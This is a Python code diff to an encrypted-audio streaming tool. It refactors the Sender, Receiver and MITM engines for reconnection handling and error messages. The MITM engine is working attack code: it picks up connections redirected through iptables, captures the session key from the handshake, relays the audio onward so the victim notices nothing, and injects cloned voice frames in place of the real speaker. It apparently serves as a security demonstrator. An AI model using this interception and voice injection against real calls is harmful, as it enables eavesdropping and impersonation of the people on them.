@@ -68,6 +68,13 @@ def _rms_level(pcm_bytes):
     return max(0.0, min(1.0, rms * 4.0))
 
 
+def _peer_closed_message(target, port):
+    return (f"the peer at {target}:{port} accepted the connection and then closed it. "
+            f"Start the Receiver (or MITM) BEFORE the sender, use the LIVE stream port "
+            f"(default 12348 — not the web UI's 8601), and check the receiver's status "
+            f"line for its own error")
+
+
 def _make_server(port, retries=8, delay=0.5):
     """Bind a listening socket, retrying briefly so a just-released port (or a
     previous session still shutting down) doesn't cause 'Address already in use'."""
@@ -153,7 +160,8 @@ class SenderEngine(_Base):
                 try:
                     sp.send_frame(sock, self.key, pcm, self.cipher)
                 except Exception as exc:
-                    self.error = str(exc)
+                    self.error = (_peer_closed_message(self.target, self.port)
+                                  if isinstance(exc, ConnectionResetError) else str(exc))
                     raise sd.CallbackStop
 
             with sd.InputStream(samplerate=sp.SAMPLE_RATE, channels=sp.CHANNELS,
@@ -164,6 +172,8 @@ class SenderEngine(_Base):
         except ConnectionRefusedError:
             self.error = (f"nothing is listening at {self.target}:{self.port} — "
                           f"start the Receiver (or MITM) FIRST, then the sender")
+        except ConnectionResetError:
+            self.error = _peer_closed_message(self.target, self.port)
         except OSError as exc:
             import errno as _errno
             if exc.errno in (_errno.EHOSTUNREACH, _errno.ENETUNREACH):
@@ -224,30 +234,81 @@ class ReceiverEngine(_Base, _PlaybackMixin):
         self.decrypt = False
         self.sender_ip = ""
         self.cipher_name = ""
+        self.audio_ok = True
         self._key = None
+        self._conn = None
+
+    def stop(self):
+        conn = self._conn
+        if conn is not None:
+            try:
+                conn.close()
+            except Exception:
+                pass
+            self._conn = None
+        super().stop()
 
     def _run(self):
         try:
             srv = self._srv = _make_server(self.port)
-            self.state = "waiting for sender"
-            conn = None
-            while self.running and conn is None:
+            while self.running:
+                self.state = "waiting for sender"
+                conn = None
+                while self.running and conn is None:
+                    try:
+                        conn, addr = srv.accept()
+                    except socket.timeout:
+                        continue
+                    except OSError:
+                        break           # socket closed by stop()
+                if conn is None:
+                    break
+                self._conn = conn
                 try:
-                    conn, addr = srv.accept()
-                except socket.timeout:
-                    continue
-                except OSError:
-                    break           # socket closed by stop()
-            if conn is None:
-                return
-            hs = sp.read_handshake(conn)
-            if not hs:
-                return
-            self._key = hs["key"]; self.cipher = hs["cipher"]
-            self.sender_ip = addr[0]
-            self.cipher_name = crypto_core.CIPHER_NAMES.get(hs["cipher"], "?")
-            self.state = "receiving"
+                    self._handle(conn, addr)
+                except Exception as exc:
+                    if self.running:
+                        self.error = str(exc)
+                finally:
+                    self._conn = None
+                    try:
+                        conn.close()
+                    except Exception:
+                        pass
+                    self.sender_ip = ""
+                    self.cipher_name = ""
+                    self._key = None
+                    self.level = 0.0
+        except Exception as exc:
+            if self.running:
+                self.error = str(exc)
+        finally:
+            if self._srv is not None:
+                try:
+                    self._srv.close()
+                except Exception:
+                    pass
+                self._srv = None
+            self.state = "stopped"; self.running = False; self.level = 0.0
+
+    def _handle(self, conn, addr):
+        hs = sp.read_handshake(conn)
+        if not hs:
+            return
+        self.error = ""
+        self._key = hs["key"]; self.cipher = hs["cipher"]
+        self.sender_ip = addr[0]
+        self.cipher_name = crypto_core.CIPHER_NAMES.get(hs["cipher"], "?")
+        self.state = "receiving"
+        self.audio_ok = True
+        out = None
+        try:
             out = self._make_output(); out.start()
+        except Exception as exc:
+            self.audio_ok = False
+            self.error = (f"no local speaker ({exc}) — still receiving and decrypting, "
+                          f"but you won't hear it on this laptop")
+        try:
             while self.running:
                 frame = sp.read_frame(conn)
                 if frame is None:
@@ -261,17 +322,12 @@ class ReceiverEngine(_Base, _PlaybackMixin):
                 else:
                     pcm = ct
                 self._play(pcm)
-            out.stop(); out.close(); conn.close()
-        except Exception as exc:
-            self.error = str(exc)
         finally:
-            if self._srv is not None:
+            if out is not None:
                 try:
-                    self._srv.close()
+                    out.stop(); out.close()
                 except Exception:
                     pass
-                self._srv = None
-            self.state = "stopped"; self.running = False; self.level = 0.0
 
 
 # ---------------------------------------------------------------------------
@@ -384,11 +440,6 @@ class MitmEngine(_Base, _PlaybackMixin):
     # --- engine thread -----------------------------------------------------
     def _run(self):
         try:
-            self.stolen_key = ""
-            self.cipher_name = ""
-            self.sender_ip = ""
-            self.relay_target = ""
-            self.relay_ok = False
             self.frames_seen = 0
             self.frames_relayed = 0
             self.frames_injected = 0
@@ -398,84 +449,130 @@ class MitmEngine(_Base, _PlaybackMixin):
                 except Exception as exc:
                     self.error = f"clone load: {exc}"
             srv = self._srv = _make_server(self.listen)
-            self.state = "waiting for sender stream"
-            conn = None
-            while self.running and conn is None:
+            while self.running:
+                self.state = "waiting for sender stream"
+                self.stolen_key = ""
+                self.cipher_name = ""
+                self.sender_ip = ""
+                self.relay_target = ""
+                self.relay_ok = False
+                conn = None
+                while self.running and conn is None:
+                    try:
+                        conn, addr = srv.accept()
+                    except socket.timeout:
+                        continue
+                    except OSError:
+                        break           # socket closed by stop()
+                if conn is None:
+                    break
+                self._conn = conn
                 try:
-                    conn, addr = srv.accept()
-                except socket.timeout:
-                    continue
-                except OSError:
-                    break           # socket closed by stop()
-            if conn is None:
-                return
-            self._conn = conn
-            self.sender_ip = addr[0]
+                    self._handle(conn, addr)
+                except Exception as exc:
+                    if self.running:
+                        self.error = str(exc)
+                finally:
+                    self._conn = None
+                    self._fwd = None
+                    try:
+                        conn.close()
+                    except Exception:
+                        pass
+        except Exception as exc:
+            if self.running:
+                self.error = str(exc)
+        finally:
+            for sock in (self._conn, self._fwd):
+                try:
+                    if sock is not None:
+                        sock.close()
+                except Exception:
+                    pass
+            self._conn = self._fwd = None
+            if self._srv is not None:
+                try:
+                    self._srv.close()
+                except Exception:
+                    pass
+                self._srv = None
+            self.state = "stopped"
+            self.running = False
+            self.level = 0.0
 
-            # If iptables REDIRECT brought this connection here, recover the REAL
-            # destination the sender aimed at and relay there automatically — the
-            # user then doesn't even have to pick the receiver by hand. Ignore it
-            # if it points back at us (a direct connection) to avoid a loop.
-            od = _original_dst(conn)
-            if od and od[0] not in _own_ips() and not (od[1] == self.listen
-                                                       and od[0] in _own_ips()):
-                self.receiver_ip, self.receiver_port = od[0], od[1]
+    def _handle(self, conn, addr):
+        self.sender_ip = addr[0]
 
-            hs = sp.read_handshake(conn)
-            if not hs:
-                self.error = "sender connected but sent no valid handshake"
-                return
-            key, cipher = hs["key"], hs["cipher"]
-            self.stolen_key = key.hex()
-            self.cipher_name = crypto_core.CIPHER_NAMES.get(cipher, "?")
-            self.state = "intercepting"
+        # If iptables REDIRECT brought this connection here, recover the REAL
+        # destination the sender aimed at and relay there automatically — the
+        # user then doesn't even have to pick the receiver by hand. Ignore it
+        # if it points back at us (a direct connection) to avoid a loop.
+        od = _original_dst(conn)
+        if od and od[0] not in _own_ips() and not (od[1] == self.listen
+                                                   and od[0] in _own_ips()):
+            self.receiver_ip, self.receiver_port = od[0], od[1]
 
-            # connect onward to the real receiver (so the victim still works)
-            self.relay_target = f"{self.receiver_ip}:{self.receiver_port}"
+        hs = sp.read_handshake(conn)
+        if not hs:
+            self.error = "sender connected but sent no valid handshake"
+            return
+        self.error = ""
+        key, cipher = hs["key"], hs["cipher"]
+        self.stolen_key = key.hex()
+        self.cipher_name = crypto_core.CIPHER_NAMES.get(cipher, "?")
+        self.state = "intercepting"
+
+        # connect onward to the real receiver (so the victim still works)
+        self.relay_target = f"{self.receiver_ip}:{self.receiver_port}"
+        fwd = None
+        try:
+            fwd = socket.create_connection((self.receiver_ip, self.receiver_port), timeout=10)
+            sp.send_handshake(fwd, key, cipher, hs["rate"], hs["channels"])
+            self._fwd = fwd
+            self.relay_ok = True
+        except Exception as exc:
+            self.error = (f"intercepted OK, but relay to {self.relay_target} failed "
+                          f"({exc}) — the receiver won't hear audio; pick the real "
+                          f"receiver in Phase ①")
             fwd = None
-            try:
-                fwd = socket.create_connection((self.receiver_ip, self.receiver_port), timeout=10)
-                sp.send_handshake(fwd, key, cipher, hs["rate"], hs["channels"])
-                self._fwd = fwd
-                self.relay_ok = True
-            except Exception as exc:
-                self.error = (f"intercepted OK, but relay to {self.relay_target} failed "
-                              f"({exc}) — the receiver won't hear audio; pick the real "
-                              f"receiver in Phase ①")
-                fwd = None
 
-            # local playback is BEST-EFFORT: a MITM laptop with no working speaker
-            # must still intercept and relay. Never let audio kill the attack.
-            out = None
-            try:
-                out = self._make_output(); out.start(); self.audio_ok = True
-            except Exception:
-                self.audio_ok = False
+        # local playback is BEST-EFFORT: a MITM laptop with no working speaker
+        # must still intercept and relay. Never let audio kill the attack.
+        out = None
+        try:
+            out = self._make_output(); out.start(); self.audio_ok = True
+        except Exception:
+            self.audio_ok = False
 
-            # clone streamer thread (paced to real time). It only writes while the
-            # operator has BOTH cut the real voice and pressed "start clone".
-            def clone_streamer():
-                idx = 0
-                dt = sp.BLOCK / sp.SAMPLE_RATE
-                next_send = time.monotonic()
-                while self.running:
-                    frames = self._clone_frames
-                    if self.injecting and self.cut and fwd is not None and frames:
-                        try:
-                            with self._send_lock:
-                                sp.send_frame(fwd, key, frames[idx % len(frames)], cipher)
-                            self.frames_injected += 1
-                        except Exception:
-                            pass
-                        idx += 1
-                        next_send += dt
-                        time.sleep(max(0.0, next_send - time.monotonic()))
-                    else:
-                        idx = 0
-                        next_send = time.monotonic()
-                        time.sleep(0.05)
-            threading.Thread(target=clone_streamer, daemon=True).start()
+        # clone streamer thread (paced to real time). It only writes while the
+        # operator has BOTH cut the real voice and pressed "start clone".
+        clone_stop = threading.Event()
 
+        def clone_streamer():
+            idx = 0
+            dt = sp.BLOCK / sp.SAMPLE_RATE
+            next_send = time.monotonic()
+            while self.running and not clone_stop.is_set():
+                frames = self._clone_frames
+                if self.injecting and self.cut and fwd is not None and frames:
+                    try:
+                        with self._send_lock:
+                            sp.send_frame(fwd, key, frames[idx % len(frames)], cipher)
+                        self.frames_injected += 1
+                    except Exception:
+                        pass
+                    idx += 1
+                    next_send += dt
+                    time.sleep(max(0.0, next_send - time.monotonic()))
+                else:
+                    idx = 0
+                    next_send = time.monotonic()
+                    time.sleep(0.05)
+
+        clone_thread = threading.Thread(target=clone_streamer, daemon=True)
+        clone_thread.start()
+
+        try:
             while self.running:
                 frame = sp.read_frame(conn)
                 if frame is None:
@@ -499,29 +596,23 @@ class MitmEngine(_Base, _PlaybackMixin):
                         self.frames_relayed += 1
                     except Exception as exc:
                         self.error = f"relay dropped: {exc}"
+        finally:
+            clone_stop.set()
+            try:
+                clone_thread.join(timeout=1.0)
+            except Exception:
+                pass
             if out is not None:
                 try:
                     out.stop(); out.close()
                 except Exception:
                     pass
-            conn.close()
             if fwd is not None:
-                sp.end_stream(fwd); fwd.close()
-        except Exception as exc:
-            if self.running:
-                self.error = str(exc)
-        finally:
-            for sock in (self._conn, self._fwd):
                 try:
-                    if sock is not None:
-                        sock.close()
+                    sp.end_stream(fwd)
                 except Exception:
                     pass
-            self._conn = self._fwd = None
-            if self._srv is not None:
                 try:
-                    self._srv.close()
+                    fwd.close()
                 except Exception:
                     pass
-                self._srv = None
-            self.state = "stopped"; self.running = False; self.level = 0.0
